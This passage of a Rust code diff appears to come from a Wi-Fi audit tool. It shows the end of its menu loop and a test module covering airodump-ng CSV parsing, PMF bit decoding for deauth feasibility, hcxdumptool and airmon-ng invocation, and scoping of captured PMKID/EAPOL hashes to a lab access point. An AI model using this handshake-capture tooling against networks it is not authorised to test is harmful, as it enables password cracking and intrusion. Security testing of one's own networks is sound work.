+            other => { println!("1-6 or q, not '{other}'"); Ok(()) }
+        };
+        if let Err(e) = r { eprintln!("  [WARN] {e}"); }
+        if !cfg.auto.is_empty() { break; }
+        choice = String::new();
+    }
+
+    println!("\n\x1b[1martifacts\x1b[0m");
+    if let Ok(rd) = fs::read_dir(&cfg.out) {
+        let mut names: Vec<String> = rd.filter_map(|e| e.ok()).map(|e| e.file_name().to_string_lossy().into_owned()).collect();
+        names.sort();
+        for n in names.iter().rev().take(6) { println!("  {n}"); }
+    }
+    println!("A .22000 file is crackable offline forever. Delete these when you are done.");
+    println!("Rotating the PSK does invalidate any earlier capture.");
+    restore_network(nm_was);
+    let _ = fs::remove_dir_all(&work);
+}
+
+fn uid() -> u32 {
+    Command::new("id").arg("-u").output()
+        .map(|o| String::from_utf8_lossy(&o.stdout).trim().parse().unwrap_or(1))
+        .unwrap_or(1)
+}
+
+// ----------------------------------------------------------------- tests
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    const HDR: &str = "BSSID, First time seen, Last time seen, channel, Speed, Privacy, Cipher, Authentication, Power, # beacons, # IV, LAN IP, ID-length, ESSID, Key";
+
+    fn csv(rows: &[&str]) -> String {
+        let mut s = String::from(HDR);
+        s.push('\n');
+        for r in rows { s.push_str(r); s.push('\n'); }
+        s.push_str("\nStation MAC, First time seen, Last time seen, Power, # packets, BSSID, Probed ESSIDs\n");
+        s
+    }
+    fn row(mac: &str, idlen: &str, essid: &str) -> String {
+        format!("{mac}, 2026-11-27 14:08:43, 2026-11-27 14:09:04,  1, 195, WPA2, CCMP, PSK, -36,        8,       11, 0.  0.  0.  0, {idlen}, {essid},")
+    }
+
+    #[test]
+    fn pmf_bits_are_not_inverted() {
+        // 0x008c as tshark decodes it on the live target: PTKSA counters 3, MFPC set,
+        // MFPR clear. Reading bit 6 as "required" produced a false deauth-impossible.
+        assert_eq!(pmf_from_rsn_cap(0x008c), (true, false));
+        assert_eq!(pmf_from_rsn_cap(0x00c0), (true, true));
+        assert_eq!(pmf_from_rsn_cap(0x0040), (false, true));
+        assert_eq!(pmf_from_rsn_cap(0x0000), (false, false));
+    }
+
+    #[test]
+    fn real_airodump_row_with_empty_key_column_parses() {
+        // airodump writes the empty Key column as ", " - a trailing space, so the row
+        // does NOT end with a comma and field-count logic about a Key column is wrong
+        let line = "02:00:5E:10:00:A1, 2026-11-27 14:08:43, 2026-11-27 14:09:04,  1, 195, WPA2, CCMP, PSK, -36,        8,       11,   0.  0.  0.  0,  19, LAB_WIFI_ROUTER_2.4, ";
+        let (aps, _) = parse_airodump_csv(&csv(&[line]));
+        assert_eq!(aps.len(), 1, "the row airodump actually writes must parse");
+        assert_eq!(aps[0].essid, "LAB_WIFI_ROUTER_2.4");
+        assert_eq!(aps[0].privacy, "WPA2");
+        assert_eq!(aps[0].akm, "PSK");
+        assert_eq!(aps[0].signal, Some(-36));
+    }
+
+    #[test]
+    fn argv_has_no_timeout_wrapping_and_no_duplicated_program() {
+        let (p, v) = argv_for("airmon-ng", &["start", "wlan0"], 0);
+        assert_eq!(p, "airmon-ng");
+        assert_eq!(v, vec!["start".to_string(), "wlan0".to_string()]);
+    }
+
+    #[test]
+    fn argv_wraps_a_timeout_correctly() {
+        let (p, v) = argv_for("hcxdumptool", &["-i", "wlan0mon"], 75);
+        assert_eq!(p, "timeout");
+        assert_eq!(v, vec!["-k", "2", "75", "hcxdumptool", "-i", "wlan0mon"]
+            .iter().map(|s| s.to_string()).collect::<Vec<String>>());
+    }
+
+    #[test]
+    fn exact_essid_resolves() {
+        let (aps, _) = parse_airodump_csv(&csv(&[&row("02:00:5E:10:00:A1", "19", "LAB_WIFI_ROUTER_2.4"),
+                                                 &row("02:00:5E:10:00:A8", "12", "LAB_WIFI_2.4")]));
+        assert_eq!(resolve(&aps, "LAB_WIFI_ROUTER_2.4"), Resolution::Unique("02:00:5e:10:00:a1".into()));
+    }
+
+    #[test]
+    fn prefix_never_matches() {
+        let (aps, _) = parse_airodump_csv(&csv(&[&row("02:00:5E:10:00:A1", "19", "LAB_WIFI_ROUTER_2.4")]));
+        assert!(matches!(resolve(&aps, "LAB_WIFI"), Resolution::None));
+        assert!(matches!(resolve(&aps, "LAB_WIFI_ROUTER"), Resolution::None));
+    }
+
+    #[test]
+    fn duplicate_essid_is_ambiguous() {
+        let (aps, _) = parse_airodump_csv(&csv(&[&row("02:00:5E:10:00:A1", "19", "LAB_WIFI_ROUTER_2.4"),
+                                                 &row("AA:BB:CC:DD:EE:FF", "19", "LAB_WIFI_ROUTER_2.4")]));
+        match resolve(&aps, "LAB_WIFI_ROUTER_2.4") {
+            Resolution::Multiple(v) => assert_eq!(v.len(), 2),
+            other => panic!("expected Multiple, got {other:?}"),
+        }
+    }
+
+    #[test]
+    fn comma_in_essid_cannot_hijack_the_target() {
+        // the regression: a hostile AP named "LAB_WIFI_ROUTER_2.4,evil" put the exact
+        // victim SSID in the field a comma-position parser reads
+        let (aps, _) = parse_airodump_csv(&csv(&[&row("02:00:5E:10:00:A1", "19", "LAB_WIFI_ROUTER_2.4"),
+                                                 &row("DE:AD:BE:EF:00:01", "24", "LAB_WIFI_ROUTER_2.4,evil")]));
+        assert_eq!(resolve(&aps, "LAB_WIFI_ROUTER_2.4"), Resolution::Unique("02:00:5e:10:00:a1".into()));
+        assert_eq!(resolve(&aps, "LAB_WIFI_ROUTER_2.4,evil"), Resolution::Unique("de:ad:be:ef:00:01".into()));
+    }
+
+    #[test]
+    fn trailing_space_inside_id_length_is_meaningful() {
+        let (aps, _) = parse_airodump_csv(&csv(&[&row("11:22:33:44:55:66", "3", "PAD"),
+                                                 &row("77:88:99:AA:BB:CC", "4", "PAD ")]));
+        assert_eq!(resolve(&aps, "PAD"), Resolution::Unique("11:22:33:44:55:66".into()));
+        assert_eq!(resolve(&aps, "PAD "), Resolution::Unique("77:88:99:aa:bb:cc".into()));
+    }
+
+    #[test]
+    fn impossible_id_length_rejects_the_row() {
+        let (aps, _) = parse_airodump_csv(&csv(&[&row("DE:AD:BE:EF:09:99", "99", "TOOLONG")]));
+        assert!(aps.is_empty());
+        let (aps2, _) = parse_airodump_csv(&csv(&[&row("DE:AD:BE:EF:09:99", "abc", "BROKEN")]));
+        assert!(aps2.is_empty());
+    }
+
+    #[test]
+    fn forged_id_length_cannot_truncate_a_longer_ssid_into_a_match() {
+        // ID-length 19 with rendered "LAB_WIFI_ROUTER_2.4evil": truncating would
+        // produce an exact match for the victim SSID. Consistency must reject it.
+        let (aps, _) = parse_airodump_csv(&csv(&[&row("DE:AD:BE:EF:10:01", "19", "LAB_WIFI_ROUTER_2.4evil")]));
+        assert!(aps.is_empty(), "row whose ID-length disagrees with the rendered ESSID must be dropped");
+        assert!(matches!(resolve(&aps, "LAB_WIFI_ROUTER_2.4"), Resolution::None));
+    }
+
+    #[test]
+    fn rendered_shorter_than_id_length_is_rejected() {
+        let (aps, _) = parse_airodump_csv(&csv(&[&row("DE:AD:BE:EF:10:02", "30", "X")]));
+        assert!(aps.is_empty());
+    }
+
+    #[test]
+    fn space_padding_beyond_id_length_is_tolerated_but_text_is_not() {
+        let (aps, _) = parse_airodump_csv(&csv(&[&row("11:22:33:44:55:66", "3", "PAD   ")]));
+        assert_eq!(aps.len(), 1, "trailing fill is airodump padding");
+        assert_eq!(aps[0].essid, "PAD");
+        let (aps2, _) = parse_airodump_csv(&csv(&[&row("11:22:33:44:55:66", "3", "PADX")]));
+        assert!(aps2.is_empty(), "non-space bytes past ID-length are not padding");
+    }
+
+    #[test]
+    fn row_without_the_key_column_still_resolves() {
+        let line = row("02:00:5E:10:00:A1", "19", "LAB_WIFI_ROUTER_2.4");
+        let line = line.trim_end_matches(',').to_string(); // no trailing Key separator
+        let (aps, _) = parse_airodump_csv(&csv(&[line.as_str()]));
+        assert_eq!(aps.len(), 1, "must not eat the SSID tail by assuming a Key column");
+        assert_eq!(aps[0].essid, "LAB_WIFI_ROUTER_2.4");
+    }
+
+    #[test]
+    fn hidden_ssid_still_parses() {
+        let (aps, _) = parse_airodump_csv(&csv(&[&row("DE:AD:BE:EF:00:02", "0", "")]));
+        assert_eq!(aps.len(), 1);
+        assert_eq!(aps[0].essid, "");
+    }
+
+    #[test]
+    fn mac_forms_normalise() {
+        assert_eq!(normalize_mac("02005E1000A1").unwrap(), "02:00:5e:10:00:a1");
+        assert_eq!(normalize_mac("02:00:5E:10:00:A1").unwrap(), "02:00:5e:10:00:a1");
+        assert_eq!(normalize_mac("zz:00:5E:10:00:A1"), None);
+        assert_eq!(normalize_mac("02:00:5E:10:00"), None);
+    }
+
+    #[test]
+    fn hashes_scope_to_the_ap_mac_field() {
+        let pmkid = "WPA*01*REDACTED*02005e1000a1*02005e2000d1*4c414231*REDACTED";
+        let eapol = "WPA*02*REDACTED*02005e1000a1*02005e2000d1*4c414231*..";
+        let other = "WPA*01*REDACTED*deadbeef0001*02005e2000d1*4c414231*00";
+        let out = scope_22000(&format!("{pmkid}\n{eapol}\n{other}\n"), "02:00:5E:10:00:A1");
+        assert_eq!(out.len(), 2, "both PMKID and EAPOL for the target, nothing else");
+        assert!(out.iter().all(|l| !l.contains("deadbeef0001")));
+    }
+
+    #[test]
+    fn secure_write_is_exclusive_and_owner_only() {
+        let dir = env::temp_dir().join(format!("wa-test-{}", std::process::id()));
+        let _ = DirBuilder::new().mode(0o700).create(&dir);
+        let p = dir.join("h.22000");
+        write_secure(&p, b"secret").unwrap();
+        assert_eq!(fs::metadata(&p).unwrap().mode() & 0o777, 0o600);
+        // a second create_new on the same path must fail rather than clobber
+        assert!(write_secure(&p, b"other").is_err());
+        assert_eq!(fs::read_to_string(&p).unwrap(), "secret");
+        let _ = fs::remove_dir_all(&dir);
+    }
+
+    #[test]
+    fn outdir_refuses_writable_or_symlinked_paths() {
+        // Deliberately NOT under /tmp: /tmp is 1777, and check_outdir refuses any
+        // world-writable ancestor on purpose - a sticky bit stops others renaming
+        // your file, but it does not stop them creating the predictable name first.
+        let home = PathBuf::from(env::var("HOME").unwrap_or_else(|_| ".".into()));
+        let dir = home.join(format!("wifi-audit-test-{}", std::process::id()));
+        let _ = fs::remove_dir_all(&dir);
+        let _ = DirBuilder::new().mode(0o700).create(&dir);
+        assert!(check_outdir(&dir).is_ok(), "a private dir in $HOME must be accepted");
+        let link = home.join(format!("wifi-audit-link-{}", std::process::id()));
+        let _ = fs::remove_file(&link);
+        std::os::unix::fs::symlink(&dir, &link).unwrap();
+        assert!(check_outdir(&link).is_err(), "a symlinked --out must be refused");
+        let world = home.join(format!("wifi-audit-world-{}", std::process::id()));
+        let _ = fs::remove_dir_all(&world);
+        let _ = DirBuilder::new().mode(0o777).create(&world);
+        assert!(check_outdir(&world).is_err(), "a 0777 --out must be refused");
+        let _ = fs::set_permissions(&world, std::fs::Permissions::from_mode(0o700));
+        assert!(check_outdir(&world).is_ok(), "accepted once the write bits are cleared");
+        let _ = fs::remove_file(&link);
+        let _ = fs::remove_dir_all(&world);
+        let _ = fs::remove_dir_all(&dir);
+    }
+
+    #[test]
+    fn tmp_is_refused_as_an_ancestor_by_design() {
+        // documents the consequence rather than hiding it: --out under /tmp fails
+        let probe = Path::new("/tmp");
+        if let Ok(m) = fs::metadata(probe) {
+            if m.mode() & 0o022 != 0 {
+                let d = probe.join(format!("wifi-audit-tmp-{}", std::process::id()));
+                let _ = DirBuilder::new().mode(0o700).create(&d);
+                assert!(check_outdir(&d).is_err(), "/tmp ancestor must be refused");
+                let _ = fs::remove_dir_all(&d);
+            }
+        }
+    }
+}
